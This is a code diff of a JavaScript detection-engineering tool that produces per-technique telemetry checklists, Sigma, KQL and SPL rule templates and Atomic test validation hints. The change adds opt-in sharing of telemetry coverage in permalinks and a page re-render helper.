-    m+=`### ${String(i+1).padStart(2,'0')}. ${s.id} - ${s.nm} [${s.tacNm}]\n- Action: ${s.a}\n- Visibility at L${d.level}: ${cv.score}% (${visLabel(cv.score).t})\n- Telemetry:\n`+s.t.src.map(k=>`    - [ ] ${SRC[k].n}`).join('\n')+'\n';
+    m+=`### ${String(i+1).padStart(2,'0')}. ${s.id} - ${s.nm} [${s.tacNm}]\n- Action: ${s.a}\n- Visibility: ${cv.score}% (${visLabel(cv.score).t}, ${originText(cv.origin)})\n- Telemetry:\n`+s.t.src.map(k=>`    - [ ] ${SRC[k].n}`).join('\n')+'\n';
     if(p){m+="- Synthetic event:\n    `"+fill(p.log,d.ctx)+"`\n- Sigma:\n```yaml\n"+buildSigma(s.id,d)+"\n```\n- KQL:\n```kusto\n"+fill(p.kql,d.ctx)+"\n```\n- SPL:\n```\n"+fill(p.spl,d.ctx)+"\n```\n";}
     else m+=`- No packaged rule. Strategy: ${s.t.det}\n`;
     m+=(hasAtomic(s.id)?`- Validate: \`Invoke-AtomicTest ${s.id}\`\n`:`- Validate: no Atomic test; use a vetted procedure\n`)+`- [ ] Alert fired  - [ ] Triage playbook exists  - Time to detect: ____\n\n`;});
@@ -2434,14 +2926,19 @@ function copy(text,msg){if(navigator.clipboard&&navigator.clipboard.writeText){n
 let tT;function toast(m){const t=document.getElementById('toast');t.textContent='✓ '+m;t.classList.add('show');clearTimeout(tT);tT=setTimeout(()=>t.classList.remove('show'),2200);}
 
 /* ============ Controls, permalink and boot ============ */
-function shareURL(d){const p=new URLSearchParams({s:d.seedStr,m:d.mot,a:d.arch,i:d.ind,l:d.level,t:d.soph,r:d.region});return location.origin+location.pathname+'#'+p.toString();}
+function hashParams(d,forShare){const p=new URLSearchParams({s:d.seedStr,m:d.mot,a:d.arch,i:d.ind,l:d.level,t:d.soph,r:d.region});
+  /* Your telemetry goes in a link only when you opted in; imported layers never do. */
+  if(COV_LINK)p.set('c',covEncode(COV_LINK));else if(forShare&&COV.share&&COV.mode==='custom')p.set('c',covEncode(COV.src));return p.toString();}
+function shareURL(d){return location.origin+location.pathname+'#'+hashParams(d,true);}
+function rerender(){if(!CURRENT)return;const y=window.scrollY||0;CURRENT.tabletop=buildTabletop(CURRENT);try{history.replaceState(null,'','#'+hashParams(CURRENT));}catch(e){}render(CURRENT);if(y>0&&window.scrollTo)try{window.scrollTo(0,y);}catch(e){}}
 function readControls(){const v=id=>document.getElementById(id).value;return {s:v('seed').trim(),m:v('motive'),a:v('arch'),i:v('industry'),l:v('maturity'),t:v('soph'),r:v('region')};}
 function setControls(c){const set=(id,v)=>{const el=document.getElementById(id);if(el&&[...el.options||[]].some(o=>o.value==v))el.value=v;else if(el&&id==='seed')el.value=v||'';};set('seed',c.s);set('motive',c.m);set('arch',c.a);set('industry',c.i);set('maturity',c.l);set('soph',c.t);set('region',c.r);}
 function run(raw){
   const cfg=resolveConfig(raw);
+  COV_LINK=raw.c?covDecode(String(raw.c)):null;
   generate(cfg);
   document.getElementById('seedUsed').textContent='Seed used: '+cfg.seedStr;
-  try{history.replaceState(null,'','#'+new URLSearchParams({s:cfg.seedStr,m:cfg.mot,a:cfg.arch,i:cfg.ind,l:cfg.level,t:cfg.soph,r:cfg.region}).toString());}catch(e){}
+  try{history.replaceState(null,'','#'+hashParams(CURRENT));}catch(e){}
   render(CURRENT);
 }
 function populate(){
@@ -2454,10 +2951,11 @@ function populate(){
   const m=document.getElementById('maturity');m.innerHTML=[1,2,3,4,5].map(l=>`<option value="${l}"${l===3?' selected':''}>L${l} · ${MATURITY[l].nm}</option>`).join('');
 }
 function boot(){
+  covLoad();
   populate();
   document.getElementById('gen').addEventListener('click',()=>run(readControls()));
   document.getElementById('seed').addEventListener('keydown',e=>{if(e.key==='Enter')run(readControls());});
-  document.getElementById('maturity').addEventListener('change',()=>{if(CURRENT){CURRENT.level=parseInt(document.getElementById('maturity').value,10);CURRENT.tabletop=buildTabletop(CURRENT);try{history.replaceState(null,'',shareURL(CURRENT).replace(/^[^#]*/,''));}catch(e){}render(CURRENT);}});
+  document.getElementById('maturity').addEventListener('change',()=>{if(CURRENT){CURRENT.level=parseInt(document.getElementById('maturity').value,10);rerender();}});
   if(location.hash.length>2){const p=Object.fromEntries(new URLSearchParams(location.hash.slice(1)));setControls(p);run(p);}
 }
 if(typeof document!=='undefined'&&document.getElementById('gen'))boot();
